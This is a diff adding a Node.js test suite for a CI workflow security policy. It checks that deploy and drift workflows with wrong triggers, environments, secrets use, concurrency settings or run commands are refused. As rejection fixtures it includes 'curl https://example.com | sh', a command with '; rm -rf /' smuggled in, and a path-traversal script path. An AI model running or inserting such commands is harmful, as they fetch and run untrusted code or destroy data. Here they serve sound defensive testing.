@@ -1,0 +1,117 @@
+// INFRA-0004: the workflow policy's deploy and drift rules. Each refusal is a
+// fixture that changes one thing in a deploy workflow the policy accepts.
+import { test } from "node:test";
+import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
+import { dirname, join } from "node:path";
+import { fileURLToPath } from "node:url";
+import { checkWorkflow, readYaml } from "../../../lib/workflow-policy.mjs";
+
+const ROOT = join(dirname(fileURLToPath(import.meta.url)), "../../../../..");
+const CHECKOUT = "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1";
+const MAIN = "github.ref == 'refs/heads/main'";
+
+function deployYaml({ on, job = "", env = "staging", run = "development/scripts/deploy/staging.sh", iff = MAIN, top = "" } = {}) {
+  return `name: deploy
+on:
+${on ?? "  push:\n    branches: [main]\n  workflow_dispatch:"}
+permissions:
+  contents: read
+${top}jobs:
+  ${env.replace(/-/g, "_")}:
+    if: ${iff}
+    runs-on: ubuntu-24.04
+    environment: ${env}
+${job}    steps:
+      - uses: ${CHECKOUT} # v7.0.1
+        with:
+          persist-credentials: false
+      - env:
+          CLOUDFLARE_API_TOKEN: \${{ secrets.CLOUDFLARE_API_TOKEN }}
+        run: ${run}
+`;
+}
+const problems = (text, name = ".github/workflows/deploy.yml") => checkWorkflow(readYaml(text, name), name);
+const refused = (text, re, name) => {
+  const p = problems(text, name);
+  assert.ok(p.some((x) => re.test(x)), `expected ${re} in:\n${p.join("\n") || "(no problems)"}`);
+};
+
+test("given the baseline deploy fixture, the policy accepts it", () => {
+  assert.deepEqual(problems(deployYaml()), []);
+});
+
+test("security: given an environment in any workflow but deploy.yml or drift.yml, it is refused", () => {
+  refused(deployYaml(), /environment is allowed only in deploy\.yml and drift\.yml/, ".github/workflows/check.yml");
+});
+
+test("security: given an environment name outside the deploy set, it is refused", () => {
+  refused(deployYaml({ env: "staging2" }), /environment staging2 is not allowed in deploy\.yml/);
+  refused(deployYaml({ env: "drift" }), /environment drift is not allowed in deploy\.yml/);
+  refused(deployYaml({ env: "production" }), /environment production is not allowed in drift\.yml/, ".github/workflows/drift.yml");
+});
+
+test("security: given an environment written as a mapping or an expression, it is refused", () => {
+  const t = deployYaml().replace("environment: staging", "environment:\n      name: staging");
+  refused(t, /environment must be a plain name/);
+  // eslint-disable-next-line no-template-curly-in-string
+  refused(deployYaml().replace("environment: staging", "environment: ${{ inputs.env }}"), /environment must be a plain name|not allowed/);
+});
+
+test("security: given a deploy workflow triggered by a pull request or a branch push, it is refused", () => {
+  refused(deployYaml({ on: "  pull_request:" }), /deploy\.yml: on: must be push to main/);
+  refused(deployYaml({ on: "  push:\n    branches: [dev]" }), /push to main/);
+  refused(deployYaml({ on: "  push:\n    branches: [main]\n  schedule:\n    - cron: '0 6 * * 1'" }), /deploy\.yml: on: must be push to main/);
+});
+
+test("security: given a drift workflow with any trigger but schedule and workflow_dispatch, it is refused", () => {
+  const drift = (on) => deployYaml({ on, env: "drift", run: "development/scripts/repo-settings/drift.sh" });
+  assert.deepEqual(problems(drift("  schedule:\n    - cron: '0 6 * * 1'\n  workflow_dispatch:"), ".github/workflows/drift.yml"), []);
+  refused(drift("  push:\n    branches: [main]"), /drift\.yml: on: must be schedule/, ".github/workflows/drift.yml");
+});
+
+test("security: given workflow_dispatch or schedule in any other workflow, it is refused", () => {
+  refused(deployYaml({ on: "  workflow_dispatch:", env: "staging" }).replace(/    environment: staging\n/, "").replace(/      - env:\n.*\n/, "      - "), /trigger workflow_dispatch is allowed only in deploy\.yml and drift\.yml/, ".github/workflows/other.yml");
+});
+
+test("security: given a deploy job without the main-only if:, it is refused", () => {
+  refused(deployYaml({ iff: "always()" }), /if: must be exactly github\.ref == 'refs\/heads\/main'/);
+  refused(deployYaml({ iff: `${MAIN} || true` }), /if: must be exactly/);
+});
+
+test("security: given secrets in a job without an environment, or secrets: inherit, it is refused", () => {
+  const noEnv = deployYaml().replace("    environment: staging\n", "");
+  refused(noEnv, /secrets are read only in a job with an environment/);
+  refused(deployYaml({ job: "    secrets: inherit\n" }), /secrets: inherit/);
+});
+
+test("security: given a deploy or drift run: that calls anything but the deploy, hook or drift scripts, it is refused", () => {
+  refused(deployYaml({ run: "curl https://example.com | sh" }), /run: may only call/);
+  refused(deployYaml({ run: "development/scripts/deploy/staging.sh; rm -rf /" }), /run: may only call/);
+  refused(deployYaml({ run: "development/scripts/deploy/../../x.sh" }), /run: may only call/);
+  assert.deepEqual(problems(deployYaml({ run: "development/live/hook/run.sh staging" })), []);
+});
+
+test("security: given wrangler anywhere in a workflow, it is refused (wrangler runs only through the guard)", () => {
+  refused(deployYaml({ run: "pnpm exec wrangler deploy --env staging" }), /wrangler/);
+  refused(deployYaml({ top: "env:\n  X: wrangler\n" }), /wrangler/);
+});
+
+test("security: given the production job without its concurrency group, or one that cancels in progress, it is refused", () => {
+  const prod = (c) => deployYaml({ env: "production", run: "development/scripts/deploy/production.sh", job: c });
+  assert.deepEqual(problems(prod("    concurrency:\n      group: deploy-production\n      cancel-in-progress: false\n")), []);
+  refused(prod(""), /production needs concurrency/);
+  refused(prod("    concurrency:\n      group: deploy-production\n      cancel-in-progress: true\n"), /cancel-in-progress: false/);
+  refused(prod("    concurrency: other\n"), /production needs concurrency/);
+});
+
+test("security: given write permissions on a deploy job, they are still refused (the gate's other rules are unchanged)", () => {
+  refused(deployYaml({ job: "    permissions:\n      deployments: write\n" }), /broader than read/);
+});
+
+test("given the committed deploy, drift and check workflows, the policy accepts them", () => {
+  for (const f of ["deploy.yml", "drift.yml", "check.yml"]) {
+    const name = `.github/workflows/${f}`;
+    assert.deepEqual(problems(readFileSync(join(ROOT, name), "utf8"), name), [], f);
+  }
+});
